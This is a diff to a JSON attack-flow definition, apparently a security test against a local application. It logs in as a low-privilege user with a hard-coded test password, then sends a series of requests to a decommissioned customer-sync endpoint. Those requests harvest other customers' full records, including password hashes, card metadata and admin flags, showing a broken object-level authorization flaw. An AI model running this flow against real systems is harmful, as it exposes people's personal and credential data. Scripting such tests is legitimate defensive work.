@@ -1,13 +1,15 @@
 {
   "id": "flow_zombie_customer_sync_data_harvest",
-  "name": "Attack: Zombie Customer-Sync Export Data Harvest",
-  "description": "An anonymous actor who discovered the decommissioned /api/v1/customer-sync backend enumerates customer references (by username, email, and user_id) with scope=full - no auth, no ownership check - to harvest full customer records: PII, mailing addresses, saved-card metadata, credential hashes, and internal-only fields (tax_id, lifetime_value, risk notes). Demonstrates BOLA + excessive data exposure on an off-schema zombie API.",
+  "name": "Attack: Zombie Customer-Sync Export Data Harvest (BOLA)",
+  "description": "A low-privilege user (GraceWilson) logs in once, then abuses the decommissioned off-schema /api/v1/customer-sync backend to harvest OTHER customers' full records with scope=full - PII, mailing addresses, saved-card metadata, credential hashes, and internal-only fields (tax_id, lifetime_value, risk notes). One ordinary user's token reads everyone's data: Broken Object Level Authorization + excessive data exposure on a zombie API that was thought decommissioned.",
   "headers": {
     "Accept": "application/json",
     "Content-Type": "application/json"
   },
   "staticVars": {
     "baseUrl": "http://localhost:8060",
+    "attackerUser": "GraceWilson",
+    "attackerPass": "GracePass7&",
     "refAlice": "AliceSmith",
     "refBob": "BobJohnson",
     "refCarol": "CarolWhite",
@@ -19,11 +21,23 @@
   },
   "steps": [
     {
+      "id": "step_attacker_login",
+      "name": "Attacker login (low-privilege user GraceWilson)",
+      "type": "request",
+      "method": "POST",
+      "url": "{{baseUrl}}/api/auth/login?username={{attackerUser}}&password={{attackerPass}}",
+      "extract": {
+        "token": "body.access_token"
+      },
+      "onFailure": "stop"
+    },
+    {
       "id": "step_harvest_alice_full",
       "name": "Harvest: AliceSmith (scope=full)",
       "type": "request",
       "method": "POST",
       "url": "{{baseUrl}}/api/v1/customer-sync",
+      "headers": { "Authorization": "Bearer {{token}}" },
       "body": { "account_ref": "{{refAlice}}", "scope": "full" },
       "extract": {
         "alice_pwd_hash": "body.password_hash",
@@ -37,6 +51,7 @@
       "type": "request",
       "method": "POST",
       "url": "{{baseUrl}}/api/v1/customer-sync",
+      "headers": { "Authorization": "Bearer {{token}}" },
       "body": { "account_ref": "{{refBob}}", "scope": "full" },
       "extract": { "bob_cards": "body.payment_methods" },
       "onFailure": "continue"
@@ -47,6 +62,7 @@
       "type": "request",
       "method": "POST",
       "url": "{{baseUrl}}/api/v1/customer-sync",
+      "headers": { "Authorization": "Bearer {{token}}" },
       "body": { "account_ref": "{{refCarol}}", "scope": "full" },
       "onFailure": "continue"
     },
@@ -56,6 +72,7 @@
       "type": "request",
       "method": "POST",
       "url": "{{baseUrl}}/api/v1/customer-sync",
+      "headers": { "Authorization": "Bearer {{token}}" },
       "body": { "account_ref": "{{refDavidEmail}}", "scope": "full" },
       "onFailure": "continue"
     },
@@ -65,6 +82,7 @@
       "type": "request",
       "method": "POST",
       "url": "{{baseUrl}}/api/v1/customer-sync",
+      "headers": { "Authorization": "Bearer {{token}}" },
       "body": { "account_ref": "{{refEveEmail}}", "scope": "full" },
       "onFailure": "continue"
     },
@@ -74,6 +92,7 @@
       "type": "request",
       "method": "POST",
       "url": "{{baseUrl}}/api/v1/customer-sync",
+      "headers": { "Authorization": "Bearer {{token}}" },
       "body": { "account_ref": "{{refQuinn}}", "scope": "full" },
       "onFailure": "continue"
     },
@@ -83,6 +102,7 @@
       "type": "request",
       "method": "POST",
       "url": "{{baseUrl}}/api/v1/customer-sync",
+      "headers": { "Authorization": "Bearer {{token}}" },
       "body": { "account_ref": "{{refAdmin}}", "scope": "full" },
       "extract": { "admin_is_admin": "body.is_admin" },
       "onFailure": "continue"
@@ -93,18 +113,20 @@
       "type": "request",
       "method": "POST",
       "url": "{{baseUrl}}/api/v1/customer-sync",
+      "headers": { "Authorization": "Bearer {{token}}" },
       "body": { "account_ref": "{{refNotFound}}", "scope": "full" },
       "onFailure": "continue"
     }
   ],
   "visualLayout": {
-    "step_harvest_alice_full": { "x": 50, "y": 50 },
-    "step_harvest_bob_full": { "x": 300, "y": 50 },
-    "step_harvest_carol_full": { "x": 550, "y": 50 },
-    "step_harvest_david_by_email": { "x": 800, "y": 50 },
-    "step_harvest_eve_by_email": { "x": 50, "y": 180 },
-    "step_harvest_quinn_full": { "x": 300, "y": 180 },
-    "step_harvest_admin_full": { "x": 550, "y": 180 },
-    "step_harvest_probe_notfound": { "x": 800, "y": 180 }
+    "step_attacker_login": { "x": 50, "y": 50 },
+    "step_harvest_alice_full": { "x": 300, "y": 50 },
+    "step_harvest_bob_full": { "x": 550, "y": 50 },
+    "step_harvest_carol_full": { "x": 800, "y": 50 },
+    "step_harvest_david_by_email": { "x": 50, "y": 180 },
+    "step_harvest_eve_by_email": { "x": 300, "y": 180 },
+    "step_harvest_quinn_full": { "x": 550, "y": 180 },
+    "step_harvest_admin_full": { "x": 800, "y": 180 },
+    "step_harvest_probe_notfound": { "x": 1050, "y": 180 }
   }
 }
